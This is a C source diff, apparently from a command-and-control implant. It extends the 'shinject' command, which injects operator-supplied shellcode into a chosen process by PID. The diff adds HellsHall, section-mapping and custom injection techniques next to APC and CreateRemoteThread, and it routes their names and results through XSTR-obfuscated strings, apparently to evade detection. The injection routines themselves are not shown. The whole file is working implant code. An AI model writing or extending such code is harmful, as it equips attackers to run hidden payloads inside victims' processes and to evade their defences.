@@ -28,6 +28,18 @@ static VOID _append_str(char** p, const char* s) {
     while (*s) *(*p)++ = *s++;
 }
 
+// Technique label for responses (XSTR'd literal table, strcmp-free: indexed).
+static const char* _tech_name(ES_INJECTION_TECHNIQUE t) {
+    switch (t) {
+    case ES_INJECT_APC:        return XSTR("apc");
+    case ES_INJECT_CRT:        return XSTR("crt");
+    case ES_INJECT_HELLSHALL:  return XSTR("hellshall");
+    case ES_INJECT_SECTION:    return XSTR("section");
+    case ES_INJECT_CUSTOM:     return XSTR("custom");
+    default:                   return XSTR("unknown");
+    }
+}
+
 VOID cmd_shinject(PINSTANCE inst, PPARSER args, PPACKAGE response) {
     // Wire order is the contract: pid -> shellcode_data -> technique.
     DWORD pid = parser_int32(args);
@@ -44,10 +56,22 @@ VOID cmd_shinject(PINSTANCE inst, PPARSER args, PPACKAGE response) {
 
     // Resolve the technique string against xstr'd literals (strcmp per the
     // no-CRT discipline; es_strcmp is the agent's own loop). Empty = apc.
+    // P4-B: hellshall/section/cascade/custom join the runtime selector.
     ES_INJECTION_TECHNIQUE tech = ES_INJECT_APC;
     if (technique && tech_len > 0) {
         if (es_strcmp(technique, XSTR("crt")) == 0) {
             tech = ES_INJECT_CRT;
+        } else if (es_strcmp(technique, XSTR("hellshall")) == 0) {
+            tech = ES_INJECT_HELLSHALL;
+        } else if (es_strcmp(technique, XSTR("section")) == 0) {
+            tech = ES_INJECT_SECTION;
+        } else if (es_strcmp(technique, XSTR("custom")) == 0) {
+            tech = ES_INJECT_CUSTOM;
+        } else if (es_strcmp(technique, XSTR("cascade")) == 0) {
+            package_add_string(inst, response,
+                XSTR("cascade requires the spawn flow (suspended initial thread); use spawn"));
+            response->is_error = TRUE;
+            return;
         } else if (es_strcmp(technique, XSTR("apc")) != 0) {
             char errbuf[128] = {0};
             char* p = errbuf;
@@ -55,7 +79,7 @@ VOID cmd_shinject(PINSTANCE inst, PPARSER args, PPACKAGE response) {
             // bounded copy — the wire string is not trusted (stack buffer)
             DWORD copy = tech_len < 64 ? tech_len : 64;
             for (DWORD i = 0; i < copy && technique[i]; i++) *p++ = technique[i];
-            _append_str(&p, "' (expected apc or crt)");
+            _append_str(&p, "' (expected apc, crt, hellshall, section or custom)");
             package_add_string(inst, response, errbuf);
             response->is_error = TRUE;
             return;
@@ -71,7 +95,7 @@ VOID cmd_shinject(PINSTANCE inst, PPARSER args, PPACKAGE response) {
         _append_str(&p, "OpenProcess(");
         p = _append_u32(p, pid);
         _append_str(&p, ") failed (technique ");
-        _append_str(&p, tech == ES_INJECT_APC ? "apc" : "crt");
+        _append_str(&p, _tech_name(tech));
         _append_str(&p, ")");
         package_add_string(inst, response, errbuf);
         response->is_error = TRUE;
@@ -81,20 +105,28 @@ VOID cmd_shinject(PINSTANCE inst, PPARSER args, PPACKAGE response) {
     HANDLE hThread = NULL;
     if (tech == ES_INJECT_APC) {
         hThread = inject_apc(inst, hProcess, sc, sc_len, &inject_step);
+    } else if (tech == ES_INJECT_HELLSHALL) {
+        hThread = inject_hellshall(inst, hProcess, sc, sc_len, &inject_step, FALSE);
+    } else if (tech == ES_INJECT_SECTION) {
+        hThread = inject_section(inst, hProcess, sc, sc_len, &inject_step);
+    } else if (tech == ES_INJECT_CUSTOM) {
+        hThread = inject_custom(inst, hProcess, sc, sc_len, &inject_step);
     } else {
         hThread = inject_crt(inst, hProcess, sc, sc_len, &inject_step);
     }
     BOOL ok = (hThread != NULL);
 
     if (ok) {
-        package_add_string(inst, response, tech == ES_INJECT_APC
-            ? XSTR("Shellcode injected via apc (Early Bird QueueUserAPC)")
-            : XSTR("Shellcode injected via crt (CreateRemoteThread)"));
+        char okbuf[96] = {0};
+        char* op = okbuf;
+        _append_str(&op, XSTR("Shellcode injected via "));
+        _append_str(&op, _tech_name(tech));
+        package_add_string(inst, response, okbuf);
     } else {
         char errbuf[128] = {0};
         char* p = errbuf;
-        _append_str(&p, "Injection via ");
-        _append_str(&p, tech == ES_INJECT_APC ? "apc" : "crt");
+        _append_str(&p, XSTR("Injection via "));
+        _append_str(&p, _tech_name(tech));
         _append_str(&p, " failed at step ");
         p = _append_u32(p, inject_step);
         DWORD gle = inst->Win32.GetLastError ? inst->Win32.GetLastError() : 0;
